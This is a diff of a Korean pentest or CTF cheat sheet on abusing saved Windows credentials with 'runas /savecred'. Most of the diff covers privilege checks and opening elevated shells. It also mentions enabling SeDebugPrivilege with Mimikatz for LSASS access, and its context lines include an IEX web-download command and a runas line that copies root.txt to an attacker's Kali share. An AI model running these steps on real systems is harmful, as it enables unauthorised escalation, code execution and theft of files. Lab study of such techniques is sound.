@@ -49,54 +49,57 @@ runas /savecred /user:Administrator "powershell -c IEX(New-Object Net.WebClient)
 :: 도메인 계정으로 실행
 runas /savecred /user:<도메인>\Administrator "cmd.exe"  # ← 수정
 ```
-## runas로 연 CMD에서 계정과 권한 확인
+## runas로 연 CMD에서 권한 확인과 새 창 실행
 
-저장된 자격증명으로 다른 계정의 CMD를 연다.
-
-```cmd
-runas /savecred /user:<컴퓨터이름>\<사용자이름> cmd
-```
-
-새 CMD에서 다음을 확인한다.
+`runas /savecred`로 연 새 CMD에서 실행한다.
 
 ```cmd
+:: 현재 CMD가 어느 계정으로 실행 중인지 확인
 whoami
+
+:: 전환한 계정에 저장된 자격증명 확인 — Target과 User를 본다
 cmdkey /list
+
+:: BUILTIN\Administrators의 상태와 High Mandatory Level 확인
 whoami /groups
+
+:: SeDebugPrivilege가 현재 CMD에 포함되어 있는지 확인
 whoami /priv | findstr /i SeDebugPrivilege
 ```
 
-- `whoami`: 새 CMD가 **어느 계정**으로 실행 중인지 확인한다.
-- `cmdkey /list`: **그 계정에 저장된 자격증명**을 확인한다. `Target`은 사용 대상, `User`는 저장된 계정이다. 비밀번호는 표시하지 않는다.
-- `whoami /groups`: `BUILTIN\Administrators`를 찾는다. `Group used for deny only`이면 **이 CMD에서는 관리자 그룹 권한이 제한된 상태**다. 관리자 CMD라면 `High Mandatory Level`도 확인할 수 있다.
-- `whoami /priv | findstr /i SeDebugPrivilege`: LSASS 접근에 필요한 권한이 현재 CMD에 있는지 확인한다. `Disabled`로 표시되어도 권한 자체는 있으며, Mimikatz의 `privilege::debug`로 활성화할 수 있다.
+`BUILTIN\Administrators`에 `Group used for deny only`가 표시되면 현재 CMD의 관리자 권한은 제한된 상태다.  
+관리자 CMD라면 `Administrators`가 활성화되어 있고 `High Mandatory Level`이 표시된다.   
+`SeDebugPrivilege`가 `Disabled`여도 권한은 포함된 것이며, Mimikatz에서 `privilege::debug`로 활성화할 수 있다.  
 
-**새 CMD 또는 PowerShell 열기**
-
-아래 명령은 모두 현재 CMD에서 실행한다.
+새 창을 여는 명령은 다음과 같다.
 
 ```cmd
-REM 현재 CMD와 같은 권한의 새 PowerShell
+:: 현재 CMD와 같은 권한의 PowerShell 열기
 start powershell.exe
 
-REM UAC 확인을 거쳐 관리자 CMD 요청
+:: UAC 확인을 거쳐 관리자 CMD 열기
 powershell.exe -NoProfile -Command "Start-Process cmd.exe -Verb RunAs"
 
-REM UAC 확인을 거쳐 관리자 PowerShell 요청
+:: UAC 확인을 거쳐 관리자 PowerShell 열기
 powershell.exe -NoProfile -Command "Start-Process powershell.exe -Verb RunAs"
 ```
 
-`start powershell.exe`는 권한을 올리지 않는다. `-Verb RunAs`를 사용한 두 명령은 UAC 확인 창을 띄우며, 승인 또는 관리자 자격증명이 필요할 수 있다.
-
-**msconfig에서 관리자 CMD 열기**
-
-관리자 그룹에 속하지만 현재 CMD가 UAC로 제한된 경우 `msconfig`를 실행한다.
+관리자 그룹 계정의 CMD가 UAC로 제한된 경우, `msconfig`에서 CMD를 여는 방법도 있다.
 
 ```cmd
+:: 시스템 구성 도구 열기
 msconfig
 ```
 
-열린 창에서 **Tools → Command Prompt → Launch**를 눌러 새 CMD를 연다. 새 CMD에서 `whoami /groups`를 다시 실행해 `Administrators` 그룹이 활성화되고 `High Mandatory Level`인지 확인한다. `Launch` 횟수로 권한이 올라가는 것이 아니라, 새 CMD를 실행한 `msconfig`의 권한을 이어받는 것이다.
+Tools → Command Prompt → Launch**를 눌러 새 CMD를 연다. 그 새 CMD에서 아래 명령을 다시 실행해 권한을 확인한다.
+
+```cmd
+:: Administrators가 Enabled group인지, High Mandatory Level이 있는지 확인
+whoami /groups
+
+:: SeDebugPrivilege가 표시되는지 확인 — Disabled여도 포함된 상태
+whoami /priv | findstr /i SeDebugPrivilege
+```
 ## root.txt / flag 직접 읽기
 
 ```bash
@@ -107,8 +110,6 @@ type C:\Temp\out.txt
 :: 또는 칼리로 바로 전송
 runas /savecred /user:Administrator "cmd.exe /c type C:\Users\Administrator\Desktop\root.txt > \\<칼리IP>\share\root.txt"
 ```
-
----
 
 ## 리버스 쉘 페이로드 준비 (칼리)
 
